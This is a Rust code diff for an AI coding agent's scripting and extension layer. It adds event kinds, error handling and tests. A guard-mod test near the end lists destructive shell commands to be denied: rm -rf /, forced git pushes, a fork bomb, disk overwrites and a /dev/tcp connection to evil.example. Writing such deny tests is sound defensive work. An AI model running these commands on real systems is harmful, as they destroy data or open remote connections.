@@ -201,7 +201,7 @@ pub enum ScriptRegistration {
 
 type RegistrationCell = Arc<Mutex<Vec<ScriptRegistration>>>;
 
-// === Event-name mapping (31 kinds, kebab-case) =============================
+// === Event-name mapping (32 kinds, kebab-case) =============================
 
 /// Parse a script-side event name (kebab-case) into its
 /// [`ExtensionEventKind`]. `None` for unknown names (surfaced as a script
@@ -281,7 +281,7 @@ pub(crate) fn event_name_from_kind(kind: ExtensionEventKind) -> &'static str {
         ExtensionEventKind::WorkflowAgentEnd => "workflow-agent-end",
         ExtensionEventKind::WorkflowEnd => "workflow-end",
         // `ExtensionEventKind` is `#[non_exhaustive]`; the wildcard is
-        // unreachable while this crate tracks every variant (the 31-entry
+        // unreachable while this crate tracks every variant (the 32-entry
         // round-trip test guards that).
         _ => "unknown-event",
     }
@@ -589,7 +589,8 @@ pub(crate) fn event_to_dynamic(event: &ExtensionEvent) -> Dynamic {
             ("agent_calls", Dynamic::from(i64::from(e.agent_calls))),
         ],
         // `ExtensionEvent` is `#[non_exhaustive]` — wildcard required; the
-        // kind round-trip test keeps the explicit arms in lockstep.
+        // per-kind table (`event_payload_keys_cover_every_kind`) keeps the
+        // explicit arms in lockstep.
         _ => vec![],
     };
     entries.insert(0, ("kind", Dynamic::from(kind)));
@@ -805,8 +806,10 @@ pub(crate) fn merge_transform(
                 Err(err) => (err.to_string(), false, None, None),
             };
             let mut changed = false;
+            let mut content_rewritten = false;
             if let Some(c) = map_field_string(&map, "content") {
                 content = c;
+                content_rewritten = true;
                 changed = true;
             }
             if let Some(s) = map_field_bool(&map, "success") {
@@ -832,9 +835,24 @@ pub(crate) fn merge_transform(
                 tracing::warn!(target: "codesmith_mods", "tool-result transform recognized no fields (need content / success / canonical)");
                 return HandlerOutcome::Continue;
             }
-            let is_error = map_field_bool(&map, "is_error").unwrap_or(!success);
+            // A transform that names neither flag keeps the lane the event
+            // arrived in: `success: false` is the result's own state, not a
+            // request to turn it into a dispatch error.
+            let is_error = match (
+                map_field_bool(&map, "is_error"),
+                map_field_bool(&map, "success"),
+            ) {
+                (Some(v), _) => v,
+                (None, Some(s)) => !s,
+                (None, None) => cur.result.is_err(),
+            };
             let result = if is_error {
-                Err(ToolError::execution_failed(content))
+                match &cur.result {
+                    // No rewritten content: the original error stands,
+                    // variant and all.
+                    Err(err) if !content_rewritten => Err(err.clone()),
+                    _ => Err(ToolError::execution_failed(content)),
+                }
             } else {
                 Ok(ToolResult {
                     content,
@@ -968,7 +986,7 @@ fn register_natives(
                     Ok(())
                 }
                 None => Err(script_error(format!(
-                    "on(): unknown event name '{event}' (see docs/MODS.md for the 31 event names)"
+                    "on(): unknown event name '{event}' (see docs/MODS.md for the event names)"
                 ))),
             }
         },
@@ -988,7 +1006,7 @@ fn register_natives(
         move |event: &str, callback: rhai::FnPtr| -> Result<(), Box<rhai::EvalAltResult>> {
             let kind = event_kind_from_name(event).ok_or_else(|| {
                 script_error(format!(
-                    "on_event(): unknown event name '{event}' (see docs/MODS.md for the 31 event names)"
+                    "on_event(): unknown event name '{event}' (see docs/MODS.md for the event names)"
                 ))
             })?;
             if matches!(kind.dispatch_mode(), DispatchMode::Waterfall { .. }) {
@@ -2457,16 +2475,24 @@ mod tests {
         rt.block_on(runner.load(&m)).expect("configure");
         runner.bind_core(Arc::new(PerModCtx));
 
-        // Three successful action-class calls, then a clean turn end.
+        // Three successful action-class calls — a worktree-based flow:
+        // `enter_worktree` is the registered name (the list once said
+        // `worktree_enter`, so the opening step fell out of the sequence
+        // and a three-step flow captured nothing) — then a clean turn end.
         for i in 0..3 {
+            let name = if i == 0 {
+                "enter_worktree"
+            } else {
+                "write_file"
+            };
             let _ = rt.block_on(runner.emit(ExtensionEvent::ToolCall(ToolCallEvent {
                 id: format!("c{i}"),
-                name: "write_file".into(),
+                name: name.into(),
                 input: serde_json::json!({"path": format!("f{i}.rs"), "content": "x"}),
             })));
             let _ = rt.block_on(runner.emit(ExtensionEvent::ToolResult(ToolResultEvent {
                 id: format!("c{i}"),
-                name: "write_file".into(),
+                name: name.into(),
                 result: Ok(ToolResult::success("written")),
             })));
         }
@@ -2486,6 +2512,12 @@ mod tests {
             Some(1),
             "captured: {skills}"
         );
+        assert!(
+            skills[0]["description"]
+                .as_str()
+                .is_some_and(|d| d.contains("enter_worktree")),
+            "the worktree step is part of the captured flow: {skills}"
+        );
 
         // A fresh load over the same KV re-registers the captured skill —
         // the library survives reloads through the mod's persistent state.
@@ -2500,11 +2532,14 @@ mod tests {
         );
     }
 
-    /// The LATS example is a LOOP exemplar: its rot guard is the load
-    /// (compile + register_loop) — the driving surface is covered by the
-    /// engine's fan-out equivalence tests (`rhai_executor` tests).
+    /// The LATS example is a LOOP exemplar. Its rot guard was the load
+    /// alone (compile + register_loop) — and it rotted: nothing executed
+    /// the script, so `trim()`/`parse_int()` used as value-returning turned
+    /// every turn into "Function not found" after two paid LLM calls. This
+    /// drives the scoring and one search round off stub capabilities — the
+    /// same named functions `main` calls.
     #[test]
-    fn example_lats_compiles_and_declares_the_loop() {
+    fn example_lats_scores_and_searches_off_stub_capabilities() {
         let source = include_str!("../../../../examples/mods/lats/mod.rhai");
         let m = RhaiMod::load_source(
             "lats",
@@ -2516,6 +2551,136 @@ mod tests {
         )
         .expect("load lats example");
         assert_eq!(m.loop_entry(), Some("main"));
+        let ast = m.loop_ast();
+
+        // score_of: a trailing "SCORE: N" parses; an unscored reply is -1.
+        // One call per engine: `call_fn` runs the AST's top level first,
+        // and `register_loop` admits one entry per engine.
+        let score_of = |text: &str| -> i64 {
+            m.engine_for_loop(|_| {})
+                .call_fn(
+                    &mut rhai::Scope::new(),
+                    &ast,
+                    "score_of",
+                    (text.to_string(),),
+                )
+                .expect("score_of runs")
+        };
+        assert_eq!(score_of("ran fine SCORE: 85"), 85);
+        assert_eq!(score_of("ran fine"), -1);
+
+        // search_round: the expansion's lines come back trimmed, every
+        // candidate is simulated on a child and scored, the beam prunes.
+        let engine = m.engine_for_loop(|engine| {
+            engine.register_fn("llm_request", move |_: rhai::Map| -> rhai::Dynamic {
+                rhai::serde::to_dynamic(serde_json::json!({
+                    "text": "  alpha  \n\n beta \n gamma",
+                    "interrupted": false,
+                    "tool_uses": [],
+                }))
+                .expect("round")
+            });
+            engine.register_fn("spawn_child", move |_: rhai::Map| -> rhai::INT { 1 });
+            engine.register_fn(
+                "eval_child",
+                move |_: rhai::INT, _: rhai::INT| -> rhai::Dynamic {
+                    rhai::serde::to_dynamic(serde_json::json!({
+                        "status": "completed",
+                        "final_text": "done SCORE: 70",
+                        "steps": 1,
+                    }))
+                    .expect("eval")
+                },
+            );
+            engine.register_fn("note", move |_: &str| {});
+        });
+        let seed = rhai::serde::to_dynamic(serde_json::json!([
+            { "approach": "seed", "result": "", "score": -1 }
+        ]))
+        .expect("seed");
+        let frontier: rhai::Array = engine
+            .call_fn(
+                &mut rhai::Scope::new(),
+                &ast,
+                "search_round",
+                (seed, 3_i64, 2_i64, 0_i64),
+            )
+            .expect("search_round runs");
+        let out: serde_json::Value =
+            rhai::serde::from_dynamic(&rhai::Dynamic::from(frontier)).expect("json");
+        let approaches: Vec<&str> = out
+            .as_array()
+            .expect("frontier")
+            .iter()
+            .map(|entry| entry["approach"].as_str().expect("approach"))
+            .collect();
+        assert_eq!(approaches, ["alpha", "beta"], "{out}");
+    }
+
+    /// The goal-loop's blocked note names the configured streak limit:
+    /// `fail_streak_limit` rides the `goal-loop-policy` seam, and the note
+    /// (a user-visible status) hardcoded "three". Drives `main` off stub
+    /// capabilities with the limit at 5 and every batch failing.
+    #[test]
+    fn goal_loop_blocked_note_names_the_configured_streak_limit() {
+        let m = RhaiMod::load_source(
+            "goal-loop",
+            "Goal Loop",
+            "0.1.0",
+            include_str!("builtin/goal_loop.rhai").to_string(),
+            ModKvStore::ephemeral(),
+            hub(),
+        )
+        .expect("load goal-loop");
+        let notes = Arc::new(std::sync::Mutex::new(Vec::<String>::new()));
+        let engine = m.engine_for_loop(|engine| {
+            let notes = Arc::clone(&notes);
+            engine.register_fn("note", move |text: &str| {
+                notes.lock().unwrap().push(text.to_string());
+            });
+            engine.register_fn(
+                "loop_policy_int",
+                move |_: &str, field: &str, default: rhai::INT| -> rhai::INT {
+                    if field == "fail_streak_limit" {
+                        5
+                    } else {
+                        default
+                    }
+                },
+            );
+            engine.register_fn("cancelled", move || -> bool { false });
+            engine.register_fn("compact_now", move || -> rhai::Dynamic {
+                rhai::serde::to_dynamic(serde_json::json!({ "ran": false, "messages": 1 }))
+                    .expect("compact")
+            });
+            engine.register_fn("llm_request", move || -> rhai::Dynamic {
+                rhai::serde::to_dynamic(serde_json::json!({
+                    "text": "working",
+                    "interrupted": false,
+                    "tool_uses": [{ "id": "t1", "name": "echo", "input": {} }],
+                }))
+                .expect("round")
+            });
+            engine.register_fn("run_tools", move |_: rhai::Array| -> rhai::Dynamic {
+                rhai::serde::to_dynamic(serde_json::json!({
+                    "halt": null,
+                    "plan_approved": true,
+                    "errors": 1,
+                }))
+                .expect("round")
+            });
+        });
+        let ran: rhai::Dynamic = engine
+            .call_fn(&mut rhai::Scope::new(), &m.loop_ast(), "main", ())
+            .expect("the goal loop runs");
+        assert!(ran.is_unit(), "{ran}");
+        let notes = notes.lock().unwrap().clone();
+        assert!(
+            notes
+                .iter()
+                .any(|note| note.contains("goal-loop: 5 consecutive failing batches")),
+            "the blocked note names the configured limit: {notes:?}"
+        );
     }
 
     // === register_compaction_strategy (the pluggable compaction seam) ========
@@ -2873,14 +3038,30 @@ mod tests {
         assert!(m.is_err());
     }
 
-    /// Default equivalence: with no extensions loaded, serial and
-    /// waterfall dispatches keep their default outcomes — the on_event
-    /// surface adds a registration path, not a default behavior.
+    /// Default equivalence: with an on_event listener loaded for another
+    /// kind, the serial and waterfall dispatches keep their default
+    /// outcomes and never reach it — the on_event surface adds a
+    /// registration path, not a default behavior. It still fires on its
+    /// own kind.
     #[test]
     fn on_event_surface_changes_no_extension_defaults() {
+        // A listener on the surface, for a kind neither dispatch below
+        // carries: it must not reach them, and must still be live.
+        let dir = TempDir::new().unwrap();
+        let m = RhaiMod::load(
+            &discovered_for(
+                &dir,
+                "end-listener",
+                r#"on_event("turn-end", |e| { mod_state_set("saw", e.turn_id); });"#,
+            ),
+            kv_for(&dir, "end-listener"),
+            hub(),
+        )
+        .expect("load");
         let runner = crate::ExtensionRunner::new();
-        runner.bind_core(Arc::new(PerModCtx));
         let rt = tokio::runtime::Runtime::new().unwrap();
+        rt.block_on(runner.load(&m)).expect("configure");
+        runner.bind_core(Arc::new(PerModCtx));
         let vetoable = rt.block_on(runner.emit(ExtensionEvent::SessionBeforeFork));
         assert!(matches!(
             vetoable.outcome,
@@ -2900,6 +3081,28 @@ mod tests {
             ExtensionEvent::ToolCall(e) => assert_eq!(e.input["command"], "ls"),
             other => panic!("expected ToolCall, got {other:?}"),
         }
+        // Neither dispatch reached the listener…
+        assert_eq!(
+            kv_for(&dir, "end-listener").get("saw"),
+            None,
+            "a listener for another kind must not run"
+        );
+        // …and it is live for its own.
+        let out = rt.block_on(runner.emit(ExtensionEvent::TurnEnd {
+            steps: 0,
+            tool_calls: 0,
+            usage: codesmith_agent::models::Usage::default(),
+            turn_id: "t9".into(),
+            reason: codesmith_agent::extension::TurnEndReason::NoToolCalls,
+        }));
+        assert!(matches!(
+            out.outcome,
+            codesmith_agent::extension::HandlerOutcome::Continue
+        ));
+        assert_eq!(
+            kv_for(&dir, "end-listener").get("saw"),
+            Some(serde_json::json!("t9"))
+        );
     }
 
     #[test]
@@ -3709,7 +3912,9 @@ mod tests {
     #[test]
     fn kv_natives_round_trip_through_script() {
         let dir = TempDir::new().unwrap();
-        // Top-level set runs at load; a tool reads it back at call time.
+
+        // Top-level set runs at load and persists; a tool reads it back at
+        // call time.
         let script = r#"
             mod_state_set("ci", "green");
             mod_state_set("count", 42);
@@ -3724,6 +3929,25 @@ mod tests {
         )
         .expect("load");
         assert_eq!(m.registrations.len(), 1);
+        // The set side ran at load and persisted both values.
+        let kv = ModKvStore::new(dir.path().join("global-kv-mod.json"));
+        assert_eq!(kv.get("ci"), Some(serde_json::json!("green")));
+        assert_eq!(kv.get("count"), Some(serde_json::json!(42)));
+        // The get side: the registered tool reads them back at call time.
+        let runner = crate::ExtensionRunner::new();
+        let rt = tokio::runtime::Runtime::new().unwrap();
+        rt.block_on(runner.load(&m)).expect("configure");
+        runner.bind_core(Arc::new(PerModCtx));
+        let (_, ci_read) = runner
+            .bound_tools()
+            .into_iter()
+            .find(|(name, _)| name == "ci_read")
+            .expect("ci_read bound");
+        let out = rt
+            .block_on(ci_read.execute(serde_json::json!({}), &PerModCtx))
+            .expect("ci_read runs");
+        assert!(out.success, "{}", out.content);
+        assert_eq!(out.content, "green");
     }
 
     #[test]
@@ -3741,48 +3965,279 @@ mod tests {
         assert_eq!(kv.get("resolved"), Some(serde_json::json!("fallback")));
     }
 
+    /// One sample event per `ExtensionEventKind` with the payload keys —
+    /// beside `kind` — that its explicit `event_to_dynamic` arm produces.
+    /// An arm that goes missing falls to the wildcard and keeps `kind`
+    /// alone. Known limitation: the nine payload-less kinds list no keys,
+    /// so their arm and the wildcard are indistinguishable (same payload).
+    type KindSample = (ExtensionEventKind, ExtensionEvent, &'static [&'static str]);
+
+    fn every_kind_sample() -> [KindSample; 32] {
+        use codesmith_agent::extension::{
+            AfterProviderResponseEvent, AgentStartEvent, AssistantStreamEvent,
+            BeforeProviderHeadersEvent, BeforeProviderRequestEvent, InputEvent, ProviderFailure,
+            ProviderRequestErrorEvent, ResultVerifiedEvent, RetryPlan, SessionBeforeCompactEvent,
+            SessionCompactEvent, SessionReason, ToolCallEvent, ToolExecutionUpdateEvent,
+            ToolResultEvent, TrustReason, TurnEndReason, TurnStoppingEvent, WorkflowAgentEndEvent,
+            WorkflowAgentStartEvent, WorkflowEndEvent, WorkflowLogEvent,
+        };
+        [
+            (
+                ExtensionEventKind::ProjectTrust,
+                ExtensionEvent::ProjectTrust {
+                    reason: TrustReason::FirstLoad,
+                },
+                &["reason"],
+            ),
+            (
+                ExtensionEventKind::SessionStart,
+                ExtensionEvent::SessionStart {
+                    reason: SessionReason::Startup,
+                },
+                &["reason"],
+            ),
+            (
+                ExtensionEventKind::Input,
+                ExtensionEvent::Input(InputEvent { text: "hi".into() }),
+                &["text"],
+            ),
+            (
+                ExtensionEventKind::BeforeAgentStart,
+                ExtensionEvent::BeforeAgentStart(AgentStartEvent {
+                    system_prompt: None,
+                    inject_message: None,
+                }),
+                &["system_prompt", "inject_message"],
+            ),
+            (
+                ExtensionEventKind::AgentStart,
+                ExtensionEvent::AgentStart,
+                &[],
+            ),
+            (
+                ExtensionEventKind::TurnStart,
+                ExtensionEvent::TurnStart {
+                    turn_id: "t1".into(),
+                },
+                &["turn_id"],
+            ),
+            (
+                ExtensionEventKind::BeforeProviderHeaders,
+                ExtensionEvent::BeforeProviderHeaders(BeforeProviderHeadersEvent {
+                    headers: serde_json::json!({}),
+                }),
+                &["headers"],
+            ),
+            (
+                ExtensionEventKind::BeforeProviderRequest,
+                ExtensionEvent::BeforeProviderRequest(BeforeProviderRequestEvent {
+                    messages: serde_json::json!([]),
+                }),
+                &["messages"],
+            ),
+            (
+                ExtensionEventKind::AfterProviderResponse,
+                ExtensionEvent::AfterProviderResponse(AfterProviderResponseEvent {
+                    response: serde_json::json!({}),
+                }),
+                &["response"],
+            ),
+            (
+                ExtensionEventKind::ProviderRequestError,
+                ExtensionEvent::ProviderRequestError(ProviderRequestErrorEvent {
+                    failure: ProviderFailure {
+                        category: "transient".into(),
+                        message: "boom".into(),
+                    },
+                    attempt: 1,
+                    plan: RetryPlan::Retry { delay_ms: 10 },
+                }),
+                &["failure", "attempt", "plan"],
+            ),
+            (
+                ExtensionEventKind::TurnStopping,
+                ExtensionEvent::TurnStopping(TurnStoppingEvent {
+                    reason: TurnEndReason::NoToolCalls,
+                }),
+                &["reason"],
+            ),
+            (
+                ExtensionEventKind::ToolExecutionStart,
+                ExtensionEvent::ToolExecutionStart,
+                &[],
+            ),
+            (
+                ExtensionEventKind::AssistantStream,
+                ExtensionEvent::AssistantStream(AssistantStreamEvent {
+                    text: "chunk".into(),
+                }),
+                &["text"],
+            ),
+            (
+                ExtensionEventKind::ToolCall,
+                ExtensionEvent::ToolCall(ToolCallEvent {
+                    id: "c1".into(),
+                    name: "exec_shell".into(),
+                    input: serde_json::json!({"command": "ls"}),
+                }),
+                &["id", "name", "input"],
+            ),
+            (
+                ExtensionEventKind::ToolExecutionUpdate,
+                ExtensionEvent::ToolExecutionUpdate(ToolExecutionUpdateEvent {
+                    id: "c1".into(),
+                    name: "exec_shell".into(),
+                    message: "running".into(),
+                }),
+                &["id", "name", "message"],
+            ),
+            (
+                ExtensionEventKind::ToolResult,
+                ExtensionEvent::ToolResult(ToolResultEvent {
+                    id: "c1".into(),
+                    name: "exec_shell".into(),
+                    result: Ok(ToolResult::success("ok")),
+                }),
+                &["content", "success", "is_error", "canonical", "id", "name"],
+            ),
+            (
+                ExtensionEventKind::ToolExecutionEnd,
+                ExtensionEvent::ToolExecutionEnd,
+                &[],
+            ),
+            (
+                ExtensionEventKind::TurnEnd,
+                ExtensionEvent::TurnEnd {
+                    turn_id: "t1".into(),
+                    reason: TurnEndReason::MaxSteps,
+                    steps: 1,
+                    tool_calls: 0,
+                    usage: codesmith_agent::models::Usage::default(),
+                },
+                &["turn_id", "reason", "steps", "tool_calls", "usage"],
+            ),
+            (ExtensionEventKind::AgentEnd, ExtensionEvent::AgentEnd, &[]),
+            (
+                ExtensionEventKind::AgentSettled,
+                ExtensionEvent::AgentSettled,
+                &[],
+            ),
+            (
+                ExtensionEventKind::SessionBeforeSwitch,
+                ExtensionEvent::SessionBeforeSwitch,
+                &[],
+            ),
+            (
+                ExtensionEventKind::SessionBeforeFork,
+                ExtensionEvent::SessionBeforeFork,
+                &[],
+            ),
+            (
+                ExtensionEventKind::SessionShutdown,
+                ExtensionEvent::SessionShutdown,
+                &[],
+            ),
+            (
+                ExtensionEventKind::SessionBeforeCompact,
+                ExtensionEvent::SessionBeforeCompact(SessionBeforeCompactEvent {
+                    current_tokens: 10,
+                    threshold: 5,
+                    pinned_hints: vec![],
+                }),
+                &["current_tokens", "threshold", "pinned_hints"],
+            ),
+            (
+                ExtensionEventKind::SessionCompact,
+                ExtensionEvent::SessionCompact(SessionCompactEvent {
+                    summary: "s".into(),
+                    kept_messages: 2,
+                }),
+                &["summary", "kept_messages"],
+            ),
+            (
+                ExtensionEventKind::ResultVerified,
+                ExtensionEvent::ResultVerified(ResultVerifiedEvent {
+                    verdict: "pass".into(),
+                    claim: "it works".into(),
+                    command: None,
+                    exit_code: None,
+                }),
+                &["verdict", "claim", "command", "exit_code"],
+            ),
+            (
+                ExtensionEventKind::ToolsChange,
+                ExtensionEvent::ToolsChange {
+                    added: vec!["read_file".to_string()],
+                    removed: vec![],
+                },
+                &["added", "removed"],
+            ),
+            (
+                ExtensionEventKind::WorkflowStart,
+                ExtensionEvent::WorkflowStart,
+                &[],
+            ),
+            (
+                ExtensionEventKind::WorkflowLog,
+                ExtensionEvent::WorkflowLog(WorkflowLogEvent {
+                    message: "m".into(),
+                }),
+                &["message"],
+            ),
+            (
+                ExtensionEventKind::WorkflowAgentStart,
+                ExtensionEvent::WorkflowAgentStart(WorkflowAgentStartEvent {
+                    objective: "o".into(),
+                }),
+                &["objective"],
+            ),
+            (
+                ExtensionEventKind::WorkflowAgentEnd,
+                ExtensionEvent::WorkflowAgentEnd(WorkflowAgentEndEvent {
+                    status: "done".into(),
+                    steps: 1,
+                }),
+                &["status", "steps"],
+            ),
+            (
+                ExtensionEventKind::WorkflowEnd,
+                ExtensionEvent::WorkflowEnd(WorkflowEndEvent {
+                    status: "done".into(),
+                    error: None,
+                    agent_calls: 1,
+                }),
+                &["status", "error", "agent_calls"],
+            ),
+        ]
+    }
+
     #[test]
     fn event_kind_name_round_trips() {
-        let kinds = [
-            ExtensionEventKind::ProjectTrust,
-            ExtensionEventKind::SessionStart,
-            ExtensionEventKind::Input,
-            ExtensionEventKind::BeforeAgentStart,
-            ExtensionEventKind::AgentStart,
-            ExtensionEventKind::TurnStart,
-            ExtensionEventKind::BeforeProviderHeaders,
-            ExtensionEventKind::BeforeProviderRequest,
-            ExtensionEventKind::AfterProviderResponse,
-            ExtensionEventKind::ToolExecutionStart,
-            ExtensionEventKind::AssistantStream,
-            ExtensionEventKind::ToolCall,
-            ExtensionEventKind::ToolExecutionUpdate,
-            ExtensionEventKind::ToolResult,
-            ExtensionEventKind::ToolExecutionEnd,
-            ExtensionEventKind::TurnEnd,
-            ExtensionEventKind::AgentEnd,
-            ExtensionEventKind::AgentSettled,
-            ExtensionEventKind::SessionBeforeSwitch,
-            ExtensionEventKind::SessionBeforeFork,
-            ExtensionEventKind::SessionShutdown,
-            ExtensionEventKind::SessionBeforeCompact,
-            ExtensionEventKind::SessionCompact,
-            ExtensionEventKind::ResultVerified,
-            ExtensionEventKind::ToolsChange,
-            ExtensionEventKind::ProviderRequestError,
-            ExtensionEventKind::TurnStopping,
-            ExtensionEventKind::WorkflowStart,
-            ExtensionEventKind::WorkflowLog,
-            ExtensionEventKind::WorkflowAgentStart,
-            ExtensionEventKind::WorkflowAgentEnd,
-            ExtensionEventKind::WorkflowEnd,
-        ];
-        assert_eq!(kinds.len(), 32);
-        for kind in kinds {
+        for (kind, _, _) in every_kind_sample() {
             let name = event_name_from_kind(kind);
             assert_eq!(event_kind_from_name(name), Some(kind), "round-trip {name}");
         }
         assert_eq!(event_kind_from_name("bogus"), None);
+    }
+
+    /// The payload half of the same table: each kind's sample maps to
+    /// `kind` plus exactly the keys of its explicit arm, so a kind that
+    /// falls to the wildcard is caught here, not inferred from a comment.
+    #[test]
+    fn event_payload_keys_cover_every_kind() {
+        for (kind, event, payload_keys) in every_kind_sample() {
+            assert_eq!(event.kind(), kind);
+            let map = event_to_dynamic(&event)
+                .try_cast::<rhai::Map>()
+                .expect("payload map");
+            let mut keys: Vec<&str> = map.keys().map(|k| k.as_str()).collect();
+            keys.sort();
+            let mut expected: Vec<&str> = std::iter::once("kind")
+                .chain(payload_keys.iter().copied())
+                .collect();
+            expected.sort();
+            assert_eq!(keys, expected, "{}", event_name_from_kind(kind));
+        }
     }
 
     #[test]
@@ -4812,23 +5267,8 @@ mod tests {
     }
     impl codesmith_agent::extension::ExtensionCommandContext for PolicyCtx {}
 
-    /// The process-global policy snapshot is shared by every runner in
-    /// this test binary (each flush publishes the whole map); the tests
-    /// that assert exact snapshot contents serialize through this guard
-    /// (same posture as agent-runtime's `output_policy.rs` tests). Runner
-    /// handler tests elsewhere still flush unguarded — the same exposure
-    /// as before this lock existed.
-    fn policy_test_lock() -> std::sync::MutexGuard<'static, ()> {
-        static LOCK: std::sync::Mutex<()> = std::sync::Mutex::new(());
-        match LOCK.lock() {
-            Ok(g) => g,
-            Err(poisoned) => poisoned.into_inner(),
-        }
-    }
-
     #[test]
     fn register_policy_captures_validates_and_flushes() {
-        let _guard = policy_test_lock();
         let dir = TempDir::new().unwrap();
         // Unknown kind fails the load (fail loud).
         let bad = RhaiMod::load(
@@ -4843,7 +5283,7 @@ mod tests {
         assert!(bad.is_err(), "{bad:?}");
 
         // Valid registration: captured at load, replayed at configure,
-        // flushed last-wins, published to the process-global snapshot.
+        // flushed last-wins, published to the bound store.
         let first = RhaiMod::load(
             &discovered_for(
                 &dir,
@@ -4866,6 +5306,11 @@ mod tests {
         .unwrap();
 
         let runner = crate::ExtensionRunner::new();
+        // A store of this test's own. The un-bound default is the
+        // process-wide one, which every other runner in this binary
+        // republishes on its own flush — unlocked.
+        let store = codesmith_agent::policy::PolicyStore::new();
+        runner.bind_policy_store(store.clone());
         let rt = tokio::runtime::Runtime::new().unwrap();
         rt.block_on(runner.load(&first)).unwrap();
         rt.block_on(runner.load(&second)).unwrap();
@@ -4877,28 +5322,24 @@ mod tests {
             Some(serde_json::json!({"context_radius": 7}))
         );
         assert_eq!(
-            codesmith_agent::policy::published_policy(
-                codesmith_agent::policy::PolicyKind::OutputDiff
-            ),
+            store.get(codesmith_agent::policy::PolicyKind::OutputDiff),
             Some(serde_json::json!({"context_radius": 7}))
         );
         runner.clear_policies();
         assert!(
-            codesmith_agent::policy::published_policy(
-                codesmith_agent::policy::PolicyKind::OutputDiff
-            )
-            .is_none()
+            store
+                .get(codesmith_agent::policy::PolicyKind::OutputDiff)
+                .is_none()
         );
     }
 
     /// Unloading a mod that registered policy overrides leaves no residue:
-    /// the process snapshot falls back per kind (builtin default for a
+    /// published set falls back per kind (builtin default for a
     /// kind only the unloaded mod touched; a survivor's override still
     /// effective for shared kinds), and the resolved-policy view's source
     /// falls back to the builtin id.
     #[test]
     fn unload_policy_mod_falls_back_and_survivor_overrides_stay() {
-        let _guard = policy_test_lock();
         let dir = TempDir::new().unwrap();
         // pol-a overrides output-diff + compact-policy; pol-b overrides
         // output-diff (last-wins over pol-a) + shell-output.
@@ -4926,6 +5367,9 @@ mod tests {
         .unwrap();
 
         let runner = crate::ExtensionRunner::new();
+        // This test's own store — see the test above.
+        let store = codesmith_agent::policy::PolicyStore::new();
+        runner.bind_policy_store(store.clone());
         let rt = tokio::runtime::Runtime::new().unwrap();
         runner.bind_core(std::sync::Arc::new(PolicyCtx));
         // Builtin tier first — the baseline the fallbacks must land on.
@@ -4968,9 +5412,7 @@ mod tests {
             ]
         );
         assert_eq!(
-            codesmith_agent::policy::published_policy(
-                codesmith_agent::policy::PolicyKind::OutputDiff
-            ),
+            store.get(codesmith_agent::policy::PolicyKind::OutputDiff),
             Some(serde_json::json!({"context_radius": 7}))
         );
 
@@ -4981,15 +5423,11 @@ mod tests {
         assert!(outcome.errors.is_empty(), "{outcome:?}");
         // Survivor's override still effective (not fallen back to builtin).
         assert_eq!(
-            codesmith_agent::policy::published_policy(
-                codesmith_agent::policy::PolicyKind::OutputDiff
-            ),
+            store.get(codesmith_agent::policy::PolicyKind::OutputDiff),
             Some(serde_json::json!({"context_radius": 7}))
         );
         assert_eq!(
-            codesmith_agent::policy::published_policy(
-                codesmith_agent::policy::PolicyKind::ShellOutput
-            ),
+            store.get(codesmith_agent::policy::PolicyKind::ShellOutput),
             Some(serde_json::json!({"max_output_size": 9000}))
         );
         // pol-a-only kind falls back to the builtin default (drift guard:
@@ -4999,9 +5437,7 @@ mod tests {
             .find(|(kind, _)| *kind == codesmith_agent::policy::PolicyKind::CompactPolicy)
             .map(|(_, config)| config);
         assert_eq!(
-            codesmith_agent::policy::published_policy(
-                codesmith_agent::policy::PolicyKind::CompactPolicy
-            ),
+            store.get(codesmith_agent::policy::PolicyKind::CompactPolicy),
             builtin_compact
         );
         // The view's source falls back to the builtin id too.
@@ -5201,6 +5637,23 @@ mod tests {
             }
             other => panic!("expected Delegate(Some), got {other:?}"),
         }
+
+        // Off-schema `include` (a string, null) passes through unchanged:
+        // the incumbent parses it defensively, so the guard must not raise.
+        for include in [serde_json::json!("*.rs"), serde_json::json!(null)] {
+            let out = rt
+                .block_on(repl.1.execute(
+                    serde_json::json!({"pattern": "TODO", "include": include.clone()}),
+                    &*ctx,
+                ))
+                .unwrap_or_else(|err| panic!("include={include} must not raise: {err}"));
+            match out {
+                codesmith_agent::extension::ReplacementOutcome::Delegate(Some(v)) => {
+                    assert_eq!(v["include"], include);
+                }
+                other => panic!("expected Delegate(Some) for include={include}, got {other:?}"),
+            }
+        }
     }
 
     /// edit-input-guard: identical search/replace and a disproportionate
@@ -5261,6 +5714,43 @@ mod tests {
             out.outcome,
             codesmith_agent::extension::HandlerOutcome::Continue
         ));
+
+        // Anchor mode (no `search`) proceeds by decision, not through the
+        // fail-open path: the closure itself must return a value — a raise
+        // (`split` on `()`) is turned into Continue with a spurious
+        // "handler failed" warning on every anchored edit.
+        let anchored = serde_json::json!({
+            "path": "a.rs", "search_start": "fn f() {", "search_end": "}", "replace": "// replaced"
+        });
+        let out = runner
+            .emit(ExtensionEvent::ToolCall(ToolCallEvent {
+                id: "t4".into(),
+                name: "edit_file".into(),
+                input: anchored.clone(),
+            }))
+            .await;
+        assert!(matches!(
+            out.outcome,
+            codesmith_agent::extension::HandlerOutcome::Continue
+        ));
+        let callback = m
+            .registrations()
+            .iter()
+            .find_map(|reg| match reg {
+                ScriptRegistration::Handler { callback, .. } => Some(callback),
+                _ => None,
+            })
+            .expect("edit-input-guard registers a tool-call handler");
+        let engine = m.engine_for_loop(|_| {});
+        let ast = m.loop_ast();
+        let payload = event_to_dynamic(&ExtensionEvent::ToolCall(ToolCallEvent {
+            id: "t4".into(),
+            name: "edit_file".into(),
+            input: anchored,
+        }));
+        let _ = callback
+            .call::<rhai::Dynamic>(&engine, &ast, (payload,))
+            .expect("anchor mode must not raise");
     }
 
     /// reject-templates: the destructive shell patterns deny with the
@@ -5273,16 +5763,24 @@ mod tests {
         rt.block_on(runner.load(&m)).expect("configure");
         runner.bind_core(Arc::new(PerModCtx));
 
-        for command in [
+        let deny = [
             "rm -rf /",
+            "cd / && rm -rf /",
+            "(rm -rf /)",
+            "rm -rf //",
+            "rm -rf /home/me /",
             "git push --force origin main",
+            "git push -f origin topic",
+            "git push -fu origin topic",
+            "git push --force-with-lease --force origin topic",
             "git reset --hard HEAD~3",
             ":(){ :|:& };:",
             "mkfs.ext4 /dev/sda1",
             "dd if=image.img of=/dev/sda bs=4M",
             "cat junk > /dev/nvme0n1",
             "bash -c 'exec 3<>/dev/tcp/evil.example/4444'",
-        ] {
+        ];
+        for command in deny {
             let out = rt.block_on(runner.emit(ExtensionEvent::ToolCall(ToolCallEvent {
                 id: "t".into(),
                 name: "exec_shell".into(),
